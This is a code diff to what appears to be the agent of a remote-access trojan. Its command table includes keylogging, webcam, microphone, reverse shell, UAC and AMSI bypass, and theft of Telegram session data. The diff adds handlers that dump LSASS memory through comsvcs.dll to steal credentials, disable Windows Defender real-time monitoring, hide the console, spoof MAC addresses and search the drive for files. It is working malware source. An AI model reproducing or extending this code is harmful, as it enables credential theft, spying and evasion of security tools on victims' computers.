@@ -1,4 +1,5 @@
-import base64, ctypes, json, logging, os, platform, re, socket, subprocess, sys, tempfile, threading, time, traceback, uuid
+# agent_template.py
+import base64, ctypes, json, logging, os, platform, re, socket, subprocess, sys, tempfile, threading, time, traceback, uuid, zipfile
 from pathlib import Path
 import requests
 
@@ -309,7 +310,6 @@ def h_adv(p):
         try:
             t = Path(os.environ["APPDATA"]) / "Telegram Desktop/tdata"
             if t.exists():
-                import zipfile
                 z = Path(tempfile.gettempdir()) / f"{uuid.uuid4().hex[:8]}.zip"
                 with zipfile.ZipFile(z, 'w', zipfile.ZIP_DEFLATED) as zf:
                     for rt, _, fs in os.walk(t):
@@ -431,6 +431,50 @@ def h_mem(p):
 def h_pwmi(p):
     _wmi(); return "ok"
 
+# НОВЫЕ ФУНКЦИИ
+def h_find(p):
+    mask = p.get("args", "*")
+    if not mask: return "err"
+    r = []
+    for root, _, files in os.walk("C:\\"):
+        for f in files:
+            if mask.lower() in f.lower():
+                r.append(os.path.join(root, f))
+                if len(r) >= 50: break
+        if len(r) >= 50: break
+    return "\n".join(r) or "not found"
+
+def h_dump(p):
+    if os.name != "nt": return "err"
+    try:
+        import subprocess
+        out = subprocess.check_output('powershell -c "rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).id C:\\Windows\\Temp\\lsass.dmp full"', shell=True, stderr=subprocess.STDOUT, creationflags=0x08000000)
+        f = Path("C:\\Windows\\Temp\\lsass.dmp")
+        if f.exists(): _f(f); f.unlink()
+        return "ok"
+    except: return "err"
+
+def h_hide(p):
+    if os.name != "nt": return "err"
+    try:
+        ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
+        return "ok"
+    except: return "err"
+
+def h_mac(p):
+    if os.name != "nt": return "err"
+    try:
+        subprocess.run('powershell -c "Set-NetAdapter -Name * -MacAddress ((1..6 | %{ \"{0:X2}\" -f (Get-Random -Max 255) }) -join \"-\")"', shell=True, creationflags=0x08000000)
+        return "ok"
+    except: return "err"
+
+def h_def(p):
+    if os.name != "nt": return "err"
+    try:
+        subprocess.run('powershell -c "Set-MpPreference -DisableRealtimeMonitoring $true"', shell=True, creationflags=0x08000000)
+        return "ok"
+    except: return "err"
+
 M = {
     "screenshot": h_scr, "screenrec": h_rec, "keylogger": h_key, "files": h_fs,
     "shell": h_sh, "clipboard": h_clip, "webcam": h_cam, "mic": h_mic,
@@ -440,6 +484,7 @@ M = {
     "autostart": h_auto, "update": lambda p: "ok", "revshell": h_rs,
     "revshell_in": h_rsi, "memexec": h_mem, "persist_wmi": h_pwmi,
     "uac": lambda p: _uac() or "ok", "amsi": lambda p: _am() or "ok",
+    "find": h_find, "dump": h_dump, "hide": h_hide, "mac": h_mac, "def": h_def
 }
 
 def _pr(u):
